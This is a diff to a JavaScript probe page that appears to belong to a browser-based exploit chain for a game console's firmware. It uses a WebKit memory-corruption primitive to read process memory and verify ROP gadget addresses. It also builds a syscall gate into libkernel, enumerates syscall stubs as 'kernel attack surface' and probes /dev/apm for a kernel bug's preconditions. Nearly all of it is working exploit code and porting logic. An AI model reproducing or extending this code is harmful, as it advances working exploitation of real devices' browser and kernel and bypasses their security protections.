@@ -5,24 +5,29 @@
     (core.js + mem.js) still be built on 14.04, and do every one of the 15
     WebKit gadgets sit where the 14.02 table says they do?
 
-    It writes nothing to the kernel. It never opens /dev/apm. It never builds
-    a kernel ROP chain. The only memory it touches is inside this web process.
+    It writes nothing to the kernel. The only memory it touches is inside this
+    web process. It opens /dev/apm once per node to see whether the substrate
+    Afterglow needs is still present, and closes each descriptor immediately --
+    the bug needs two descriptors on one unit, and this page never makes two.
 
-    Three outcomes:
+    Four outcomes:
 
-      PROBE-PASS           primitive landed, all 15 gadgets verified at the
-                           table's addresses. 14.04 is a three-table port.
+      PROBE-PASS           primitive landed, gadgets verified, the syscall gate
+                           returns real values. 14.04 is a three-table port.
       PROBE-WEBKIT-MOVED   primitive landed, some gadgets are not where the
-                           table says. The report carries their real RVAs, so
-                           the table can be corrected from this page alone.
+                           table says, or one is unaccounted for. The report
+                           carries their real RVAs, so the table can be
+                           corrected from this page alone.
+      PROBE-SYSCALL-FAIL   primitive landed and every gadget verified, but no
+                           syscall returned. libkernel's base or stub layout
+                           moved; the report prints both candidate bases.
       PROBE-PRIMITIVE-FAIL the primitive did not land at all. The WebKit bug
                            itself was patched; the job is a new userland bug.
 
-    A fourth section runs only after PASS: it builds the syscall gate
-    (callAddr -> libkernel stub) and enumerates every syscall stub physically
-    present in libkernel. That list is the kernel attack surface available
-    from the browser process, and it is the starting point for hunting a
-    fresh 14.04 kernel bug.
+    After the gate works, the page enumerates every syscall stub physically
+    present in libkernel. That list is the kernel attack surface available from
+    the browser process, and it is the starting point for hunting a fresh
+    14.04 kernel bug.
 */
 
 import { establishPrimitive } from "./core.js";
@@ -130,6 +135,16 @@ const WEBKIT_GADGETS = [
 
 /* ------------------------------------------------------- byte helpers */
 
+/*
+    window.p exposes read1/read2/read4/read8, leakval and -- added here --
+    readInto. The bulk path is the one that matters: readInto moves a whole
+    carrier window (0x100 bytes) per aim, while an 8-byte loop would cost 32
+    times as many round-trips through the primitive.
+*/
+function readBlock(p, addr, len) {
+  return p.readInto(new Uint8Array(len), addr, len);
+}
+
 function matches(p, at, pattern) {
   for (let i = 0; i < pattern.length; i++) {
     const want = pattern[i];
@@ -164,8 +179,7 @@ function relocate(p, base, centerRva, pattern, span) {
 
   let buf;
   try {
-    buf = new Uint8Array(n);
-    p.readInto(buf, base.add32(start), n);
+    buf = readBlock(p, base.add32(start), n);
   } catch (e) {
     return { hits: [], why: "read failed: " + (e && e.message) };
   }
@@ -472,18 +486,26 @@ async function main() {
   say("[5] scanning " + hex(scanLen) + " of libkernel for syscall stubs");
   say("    (override with ?scan=<hex> if the module is bigger or smaller)");
 
-  const stubs = new Map();
-  {
+  /*
+      k__error is inherited from 13.52. If it moved, the derived base is off
+      by the difference, and the only symptom is a scan that finds nothing.
+      So scan the realigned base first, then the raw one, and keep whichever
+      actually carries stubs. The base is then proven rather than assumed.
+  */
+  function scanStubs(base, len) {
+    const found = new Map();
     const CHUNK = 0x1000;
-    const buf = new Uint8Array(CHUNK + 16);
-    let hits = 0;
-    for (let o = 0; o < scanLen; o += CHUNK) {
-      const n = Math.min(CHUNK, scanLen - o);
+    const REPORT_EVERY = 16; /* 0x10000 bytes */
+    for (let o = 0; o < len; o += CHUNK) {
+      const n = Math.min(CHUNK, len - o);
+      if (o !== 0 && o % (CHUNK * REPORT_EVERY) === 0) {
+        say("    ... " + hex(o) + " / " + hex(len) + ", " + found.size + " stubs");
+      }
+      let buf;
       try {
-        p.readInto(buf, libkernelBase.add32(o), n);
+        buf = readBlock(p, base.add32(o), n);
       } catch (e) {
-        say("    scan stopped at " + hex(o) + ": " + (e && e.message));
-        break;
+        return { found: found, stoppedAt: o, why: e && e.message };
       }
       for (let i = 0; i + 12 <= n; i++) {
         if (buf[i] !== 0x48 || buf[i + 1] !== 0xc7 || buf[i + 2] !== 0xc0) continue;
@@ -491,18 +513,45 @@ async function main() {
         if (buf[i + 10] !== 0x0f || buf[i + 11] !== 0x05) continue;
         const num =
           buf[i + 3] | (buf[i + 4] << 8) | (buf[i + 5] << 16) | (buf[i + 6] << 24);
-        if (!stubs.has(num)) {
-          stubs.set(num, o + i);
-          hits++;
-        }
+        if (!found.has(num)) found.set(num, o + i);
       }
     }
-    say("    " + hits + " distinct stubs found");
+    return { found: found, stoppedAt: null, why: null };
   }
 
+  const candidates = [];
+  if (adjust !== 0) candidates.push(["realigned", libkernelBase]);
+  candidates.push(["raw", errorFn.sub32(off.k__error)]);
+
+  let stubs = new Map();
+  let usedBase = libkernelBase;
+  for (let i = 0; i < candidates.length; i++) {
+    const label = candidates[i][0];
+    const base = candidates[i][1];
+    const r = scanStubs(base, scanLen);
+    say(
+      "    " + label + " base " + base.toString() + " -> " +
+        r.found.size + " stubs" +
+        (r.stoppedAt !== null ? " (stopped at " + hex(r.stoppedAt) + ")" : ""),
+    );
+    if (r.found.size > stubs.size) {
+      stubs = r.found;
+      usedBase = base;
+    }
+    /*
+        Eight exact 12-byte stub matches cannot be a coincidence, and a base
+        that is off by a page or two finds none. Bailing here means the
+        common case -- the realigned base is right -- costs one scan, not two.
+    */
+    if (stubs.size >= 8) break;
+  }
+
+  libkernelBase = usedBase;
+  say("    using " + libkernelBase.toString() + ", " + stubs.size + " distinct stubs");
+
   if (!stubs.size) {
-    say("    no stubs -- libkernel is not where the table says it is");
-    verdict("PROBE-WEBKIT-MOVED", "libkernel base resolved but carries no syscall stubs");
+    say("    no stubs under either base -- libkernel is not where the table says");
+    verdict("PROBE-SYSCALL-FAIL", "no syscall stubs at either candidate base");
     return;
   }
 
@@ -549,9 +598,9 @@ async function main() {
   const interesting = [
     [5, "open"], [6, "close"], [54, "ioctl"], [74, "mprotect"],
     [97, "socket"], [105, "setsockopt"], [202, "sysctl"], [362, "kqueue"],
-    [363, "kevent"], [477, "mmap"], [487, "cpuset_getaffinity"],
-    [488, "cpuset_setaffinity"], [592, "dynlib_get_list"],
-    [593, "dynlib_get_info"],
+    [363, "kevent"], [432, "thr_self"], [477, "mmap"],
+    [487, "cpuset_getaffinity"], [488, "cpuset_setaffinity"],
+    [592, "dynlib_get_list"], [593, "dynlib_get_info"],
   ];
   say("");
   say("    named ones present:");
@@ -656,17 +705,34 @@ async function main() {
   /* -- verdict --------------------------------------------------------- */
 
   say("");
-  if (moved.length === 0) {
+
+  /*
+      Two independent things can fail, and they mean different jobs:
+
+        the gate   -- gadgets verified but no syscall returned. WebKit is
+                      intact but libkernel is not where the table says, so
+                      the base or the stub layout moved.
+        the bug    -- the primitive itself did not land, caught at stage 1.
+
+      A gadget that relocated is not a failure; it is the corrected offset,
+      and the run reports it so the table can be updated.
+  */
+  const gadgetNote =
+    moved.length === 0
+      ? "15/15 gadgets at table addresses"
+      : moved.length + " gadget(s) relocated and verified -- see corrected table above";
+
+  if (syscallOk === 0) {
     verdict(
-      "PROBE-PASS",
-      "primitive landed, 15/15 gadgets at table addresses, " +
-        syscallOk + " syscalls called",
+      "PROBE-SYSCALL-FAIL",
+      "primitive landed and " + gadgetNote + ", but no syscall returned -- " +
+        "libkernel base or stub layout moved",
     );
   } else {
     verdict(
       "PROBE-PASS",
-      "primitive landed, " + moved.length + " gadget(s) relocated and verified, " +
-        syscallOk + " syscalls called -- see corrected table above",
+      "primitive landed, " + gadgetNote + ", " + syscallOk + " syscalls called, " +
+        "apm " + (apmUnits > 0 ? "clones (" + apmUnits + "/8)" : "did not clone"),
     );
   }
 }
